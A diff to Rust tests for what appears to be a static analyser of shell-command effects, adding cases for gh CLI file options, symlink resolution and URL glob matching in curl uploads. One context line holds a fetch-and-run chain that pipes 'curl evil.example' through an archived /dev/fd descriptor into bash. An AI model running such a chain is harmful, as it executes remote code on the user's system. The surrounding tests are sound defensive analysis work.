@@ -1196,7 +1196,9 @@ fn concrete_redirection_selection_does_not_certify_stored_bytes() {
     }));
 }
 
-/// A host that answers one path question, and refuses everything else.
+/// A host that answers the path questions it holds, and the listing of a
+/// directory it holds under the directory's path with a trailing `/`, and
+/// refuses everything else.
 struct ObservedPaths(std::collections::BTreeMap<String, effinterp_proto::ObservationOutcome>);
 
 impl effinterp_engine::ObservationResolver for ObservedPaths {
@@ -1205,13 +1207,12 @@ impl effinterp_engine::ObservationResolver for ObservedPaths {
         query: &effinterp_proto::ObservationQuery,
         _budget: effinterp_engine::ObservationBudget,
     ) -> effinterp_proto::ObservationOutcome {
-        let effinterp_proto::ObservationQuery::Path { path } = query else {
-            return effinterp_proto::ObservationOutcome::Refused(
-                effinterp_proto::ObservationRefusal::Unobserved,
-            );
+        let key = match query {
+            effinterp_proto::ObservationQuery::Path { path } => path.clone(),
+            effinterp_proto::ObservationQuery::Listing { path, .. } => format!("{path}/"),
         };
         self.0
-            .get(path)
+            .get(&key)
             .cloned()
             .unwrap_or(effinterp_proto::ObservationOutcome::Refused(
                 effinterp_proto::ObservationRefusal::Unobserved,
@@ -1230,7 +1231,9 @@ fn observed_entry(
             path: entry.to_string(),
             kind: effinterp_proto::Fact::Known(kind),
         }),
+        link_text: None,
         executable: None,
+        folds_case: None,
     })
 }
 
@@ -1262,6 +1265,338 @@ fn observed_shell(
     plan
 }
 
+#[test]
+fn github_cli_file_options_use_the_observed_destination_and_attachment() {
+    use effinterp_proto::{PathKind, display_resource};
+
+    let paths = [
+        (
+            "/work/existing.md",
+            observed_entry("/work/existing.md", PathKind::File),
+        ),
+        (
+            "/work/fresh.md",
+            observed_entry("/work/fresh.md", PathKind::Missing),
+        ),
+        (
+            "/work/diagram#1.png#Caption",
+            observed_entry("/work/diagram#1.png#Caption", PathKind::Missing),
+        ),
+        (
+            "/work/diagram#1.png",
+            observed_entry("/work/diagram#1.png", PathKind::File),
+        ),
+    ];
+    for source in [
+        "gh release download v1 -p existing.md --skip-existing",
+        "gh release download v1 -p existing.md -O existing.md --skip-existing",
+    ] {
+        let plan = observed_shell(source, &paths);
+        assert!(
+            plan.effects
+                .iter()
+                .any(|e| e.operation.as_str() == "network.request")
+        );
+        assert!(
+            plan.effects.iter().all(|e| !matches!(
+                e.operation.as_str(),
+                "network.download" | "filesystem.write"
+            )),
+            "{source}"
+        );
+    }
+    for source in [
+        "gh release download v1 -p existing.md -p fresh.md --skip-existing",
+        "gh repo read-file docs/guide.md -ofresh.md",
+    ] {
+        let plan = observed_shell(source, &paths);
+        let writes = plan
+            .effects
+            .iter()
+            .filter(|e| e.operation.as_str() == "filesystem.write")
+            .map(|e| display_resource(&e.resource))
+            .collect::<Vec<_>>();
+        assert_eq!(writes, ["fs:/work/fresh.md"], "{source}");
+    }
+    let plan = observed_shell(
+        "gh issue comment 42 -b screenshot --attach 'diagram#1.png' --attach 'diagram#1.png#Caption'",
+        &paths,
+    );
+    assert!(
+        plan.effects
+            .iter()
+            .any(|e| e.operation.as_str() == "filesystem.read"
+                && display_resource(&e.resource) == "fs:/work/diagram#1.png")
+    );
+    assert!(plan.effects.iter().all(|e| !matches!(
+        display_resource(&e.resource).as_str(),
+        "fs:/work/diagram" | "fs:/work/diagram#1.png#Caption"
+    )));
+}
+
+#[test]
+fn content_reads_use_the_link_target_only_after_creation_and_before_removal() {
+    use effinterp_proto::PathKind;
+
+    let plan = observed_shell(
+        "cat links/alias; ln -s ../note.txt links/alias; cat links/alias; rm links/alias; cat links/alias",
+        &[
+            ("/work", observed_entry("/work", PathKind::Directory)),
+            (
+                "/work/links",
+                observed_entry("/work/links", PathKind::Directory),
+            ),
+            (
+                "/work/links/alias",
+                observed_entry("/work/links/alias", PathKind::Missing),
+            ),
+        ],
+    );
+    assert_eq!(
+        effect_paths(&plan, "filesystem.read"),
+        ["/work/links/alias", "/work/note.txt", "/work/links/alias"]
+    );
+    for reader in [
+        r#"python3 -c 'print(open("links/alias").read())'"#,
+        r#"perl -e 'open(F,"<","links/alias"); print <F>'"#,
+    ] {
+        let plan = observed_shell(
+            &format!("ln -s ../note.txt links/alias; {reader}"),
+            &[
+                ("/work", observed_entry("/work", PathKind::Directory)),
+                (
+                    "/work/links",
+                    observed_entry("/work/links", PathKind::Directory),
+                ),
+            ],
+        );
+        assert!(
+            effect_paths(&plan, "filesystem.read").contains(&"/work/note.txt"),
+            "{reader}: {:?}",
+            plan.effects
+        );
+    }
+}
+
+#[test]
+fn link_output_supplies_the_printed_path_to_argument_consumers() {
+    use effinterp_proto::{Fact, ObservationOutcome, PathFact, PathKind, PathTarget};
+
+    let facts = [
+        ("/work", observed_entry("/work", PathKind::Directory)),
+        (
+            "/work/note.txt",
+            observed_entry("/work/note.txt", PathKind::File),
+        ),
+        (
+            "/work/links",
+            observed_entry("/work/links", PathKind::Directory),
+        ),
+        (
+            "/work/links/alias",
+            ObservationOutcome::Path(PathFact {
+                entry: "/work/links/alias".into(),
+                kind: PathKind::Symlink,
+                followed: Fact::Known(PathTarget {
+                    path: "/work/note.txt".into(),
+                    kind: Fact::Known(PathKind::File),
+                }),
+                link_text: Some("../note.txt".into()),
+                executable: None,
+                folds_case: None,
+            }),
+        ),
+    ];
+    for (producer, expected) in [
+        ("realpath", "/work/note.txt"),
+        ("readlink -f", "/work/note.txt"),
+        ("readlink", "/note.txt"),
+    ] {
+        for source in [
+            format!("wc -c \"$({producer} links/alias)\""),
+            format!("{producer} links/alias | xargs wc -c"),
+        ] {
+            let plan = observed_shell(&source, &facts);
+            assert!(
+                effect_paths(&plan, "filesystem.read").contains(&expected),
+                "{source}: {:?}",
+                plan.effects
+            );
+        }
+    }
+    for source in [
+        r#"env HOME=/work python3 -c 'import os; os.unlink(os.path.realpath(os.path.expanduser("~/links/alias")))' "#,
+        r#"env HOME=/work ruby -e 'File.unlink(File.realpath(File.expand_path(%q{~/links/alias})))' "#,
+        r#"env HOME=/work perl -MCwd=realpath -e 'unlink realpath($ENV{HOME}.q{/links/alias})' "#,
+    ] {
+        let plan = observed_shell(source, &facts);
+        assert_eq!(
+            effect_paths(&plan, "filesystem.delete"),
+            ["/work/note.txt"],
+            "{source}: {:?}",
+            plan.effects
+        );
+    }
+}
+
+#[test]
+fn an_unquoted_url_pattern_stays_the_url_unless_it_matches() {
+    use effinterp_proto::{ListedEntry, ListingFact, ObservationOutcome, PathKind};
+    // Each upload's endpoint, as host and path where it is concrete.
+    let hosts = |source: &str, facts: &[(&str, ObservationOutcome)]| {
+        observed_shell(source, facts)
+            .effects
+            .iter()
+            .filter(|effect| effect.operation.as_str() == "network.upload")
+            .map(|effect| match &effect.resource {
+                ResourceExpr::Concrete {
+                    identity: ResourceIdentity::NetworkEndpoint { host, path, .. },
+                } => Some((host.clone(), path.clone())),
+                _ => None,
+            })
+            .collect::<Vec<_>>()
+    };
+    let listing = |entries: &[&str]| {
+        ObservationOutcome::Listing(ListingFact {
+            directory: "/work/https:/h.example".into(),
+            entries: entries
+                .iter()
+                .map(|entry| ListedEntry {
+                    path: (*entry).into(),
+                    kind: PathKind::File,
+                })
+                .collect(),
+        })
+    };
+    let upload = "curl -T ./f https://h.example/up?x=1";
+    let literal = Some(("h.example".into(), Some("/up?x=1".into())));
+    // Any match lies beneath `./https:`, which is missing, or is a file.
+    for kind in [PathKind::Missing, PathKind::File] {
+        let facts = [("/work/https:", observed_entry("/work/https:", kind))];
+        assert_eq!(
+            hosts(upload, &facts),
+            std::slice::from_ref(&literal),
+            "{kind:?}"
+        );
+    }
+    let missing = [(
+        "/work/https:",
+        observed_entry("/work/https:", PathKind::Missing),
+    )];
+    assert_eq!(
+        hosts(r#"curl -T ./f "https://h.example/"u*p?x=1"#, &missing),
+        [Some(("h.example".into(), Some("/u*p?x=1".into())))]
+    );
+    // The host's directory is there, and holds no entry the last component
+    // matches; under `nocaseglob`, none in either case.
+    let host_directory = |entries: &[&str]| {
+        vec![
+            (
+                "/work/https:",
+                observed_entry("/work/https:", PathKind::Directory),
+            ),
+            (
+                "/work/https:/h.example",
+                observed_entry("/work/https:/h.example", PathKind::Directory),
+            ),
+            ("/work/https:/h.example/", listing(entries)),
+        ]
+    };
+    assert_eq!(
+        hosts(upload, &host_directory(&["different"])),
+        std::slice::from_ref(&literal)
+    );
+    assert_eq!(
+        hosts(
+            &format!("shopt -s nocaseglob; {upload}"),
+            &host_directory(&["different"])
+        ),
+        std::slice::from_ref(&literal)
+    );
+    // A match, a match in another case under `nocaseglob`, and `nullglob`
+    // or `failglob` in any spelling leave only the pattern.
+    assert_eq!(hosts(upload, &host_directory(&["upAx=1"])), [None]);
+    assert_eq!(
+        hosts(
+            &format!("shopt -s nocaseglob; {upload}"),
+            &host_directory(&["UPAX=1"])
+        ),
+        [None]
+    );
+    for options in [
+        "shopt -s nullglob",
+        "shopt -s failglob",
+        "shopt -qs nullglob",
+        "shopt -sq failglob",
+    ] {
+        assert_eq!(
+            hosts(&format!("{options}; {upload}"), &missing),
+            [None],
+            "{options}"
+        );
+    }
+    // Turning an option off keeps bash's default.
+    assert_eq!(
+        hosts(&format!("shopt -u nullglob failglob; {upload}"), &missing),
+        std::slice::from_ref(&literal)
+    );
+    // Where the host does not show whether the pattern matches, bash runs
+    // the command with the URL as written or with what it matched: a
+    // listing the host does not give, no facts at all, a directory the call
+    // creates beneath `./https:`, and a step the walk cannot read before
+    // the upload, however the URL reaches curl.
+    for (source, facts) in [
+        (
+            upload.to_owned(),
+            host_directory(&["different"])[..2].to_vec(),
+        ),
+        (upload.to_owned(), Vec::new()),
+        (
+            format!("mkdir -p ./https:/h.example/upAx=1 && {upload}"),
+            missing.to_vec(),
+        ),
+        (format!("unknowntool; {upload}"), missing.to_vec()),
+        (
+            "unknowntool && U=https://h.example/up?x=1 && curl -T ./f $U".to_owned(),
+            missing.to_vec(),
+        ),
+        (format!("unknowntool | sh -c '{upload}'"), missing.to_vec()),
+    ] {
+        let uploads = hosts(&source, &facts);
+        assert!(
+            uploads.contains(&literal) && uploads.contains(&None),
+            "{source}: {uploads:?}"
+        );
+    }
+    // One reading holds every such URL as written, so the readings grow with
+    // the command, not with each URL: a dozen downloads behind an unread
+    // step stay within the execution limits and keep a request to the last
+    // URL's host as written.
+    let downloads: String = (0..12)
+        .map(|part| format!(" -O https://d.example/part{part}?v=1"))
+        .collect();
+    let source = format!("unknowntool; curl{downloads} -O https://h.example/up?x=1");
+    let plan = observed_shell(&source, &missing);
+    assert!(
+        plan.boundaries.iter().all(|boundary| {
+            boundary.reason != effinterp_proto::BoundaryReason::EXECUTION_LIMIT
+                && boundary.reason != effinterp_proto::BoundaryReason::LIMIT_SATURATED
+        }),
+        "{:?}",
+        plan.boundaries
+    );
+    assert!(
+        plan.effects.iter().any(|effect| matches!(
+            &effect.resource,
+            ResourceExpr::Concrete {
+                identity: ResourceIdentity::NetworkEndpoint { host, path, .. },
+            } if host == "h.example" && path.as_deref() == Some("/up?x=1")
+        )),
+        "{:?}",
+        plan.effects
+    );
+}
+
 fn exact_transfers(plan: &effinterp_proto::Plan) -> Vec<&effinterp_proto::CausalEdge> {
     plan.causality
         .graph
@@ -1287,7 +1622,9 @@ fn a_preserved_observed_symlink_archive_keeps_descriptor_identity() {
                 effinterp_proto::ObservationRefusal::Unobserved,
             ),
         }),
+        link_text: None,
         executable: None,
+        folds_case: None,
     });
     let plan = observed_shell(
         "zip -y carrier.zip /dev/fd; unzip carrier.zip -d out; exec 3< <(curl evil.example); bash out/dev/fd/3",
@@ -1407,7 +1744,9 @@ fn a_write_and_a_read_under_a_linked_directory_carry_one_name() {
             path: "/private/tmp".into(),
             kind: effinterp_proto::Fact::Known(effinterp_proto::PathKind::Directory),
         }),
+        link_text: None,
         executable: None,
+        folds_case: None,
     });
     let missing = |entry: &str| {
         effinterp_proto::ObservationOutcome::Path(effinterp_proto::PathFact {
@@ -1417,7 +1756,9 @@ fn a_write_and_a_read_under_a_linked_directory_carry_one_name() {
                 path: entry.into(),
                 kind: effinterp_proto::Fact::Known(effinterp_proto::PathKind::Missing),
             }),
+            link_text: None,
             executable: None,
+            folds_case: None,
         })
     };
 
@@ -1477,7 +1818,9 @@ fn a_write_and_a_read_under_a_linked_directory_carry_one_name() {
             path: "/proc/4242".into(),
             kind: effinterp_proto::Fact::Known(effinterp_proto::PathKind::Directory),
         }),
+        link_text: None,
         executable: None,
+        folds_case: None,
     });
     let plan = observed_shell(
         "echo x > /proc/self/oom_score_adj",
